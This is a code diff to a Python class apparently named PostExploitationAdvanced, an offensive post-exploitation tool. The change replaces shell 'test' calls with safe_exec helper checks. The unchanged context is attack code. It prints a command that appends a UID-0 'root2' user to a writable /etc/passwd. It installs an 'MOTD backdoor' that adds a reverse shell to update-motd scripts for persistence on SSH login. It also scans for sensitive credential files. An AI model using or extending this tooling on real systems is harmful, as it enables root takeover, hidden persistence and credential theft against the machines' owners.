@@ -122,9 +122,9 @@ class PostExploitationAdvanced:
         self.log(f"[PrivEsc] Checking /etc/passwd writability on {target}", "info")
         try:
             writable = self.run_command("ls -la /etc/passwd 2>/dev/null")
-            world_writable = self.run_command("test -w /etc/passwd && echo 'WRITABLE' || echo 'NOT WRITABLE'")
-            result = f"/etc/passwd permissions: {writable}\nWrite access: {world_writable}"
-            if "WRITABLE" in world_writable and "NOT" not in world_writable:
+            is_writable = safe_exec.is_writable("/etc/passwd")
+            result = f"/etc/passwd permissions: {writable}\nWrite access: {'WRITABLE' if is_writable else 'NOT WRITABLE'}"
+            if is_writable:
                 result += "\n[!] /etc/passwd is writable - can create root user!"
                 result += "\nExploit: echo 'root2:$(openssl passwd -1 -salt salt password):0:0:root:/root:/bin/bash' >> /etc/passwd"
             return result
@@ -351,9 +351,9 @@ WantedBy=multi-user.target"""
         self.log(f"[Persistence] Installing MOTD backdoor on {target}", "info")
         try:
             motd_check = self.run_command("ls -la /etc/update-motd.d/ 2>/dev/null")
-            writable = self.run_command("test -w /etc/update-motd.d/ && echo 'WRITABLE' || echo 'NOT WRITABLE'")
-            result = f"MOTD scripts:\n{motd_check}\nWrite access: {writable}\n"
-            if "WRITABLE" in writable:
+            is_writable = safe_exec.is_writable("/etc/update-motd.d/")
+            result = f"MOTD scripts:\n{motd_check}\nWrite access: {'WRITABLE' if is_writable else 'NOT WRITABLE'}\n"
+            if is_writable:
                 result += "\n[!] /etc/update-motd.d/ is writable!"
                 result += "\nAdd reverse shell to numbered script for persistence on SSH login"
             return result
@@ -396,8 +396,7 @@ WantedBy=multi-user.target"""
             ]
             found = []
             for f in linux_files + windows_files:
-                check = self.run_command(f'test -f "{f}" && echo "EXISTS:{f}" 2>/dev/null')
-                if "EXISTS" in check:
+                if safe_exec.is_file(f):
                     found.append(f)
             return "Sensitive files found:\n" + \
                 "\n".join(found) if found else "No sensitive files found in common locations"
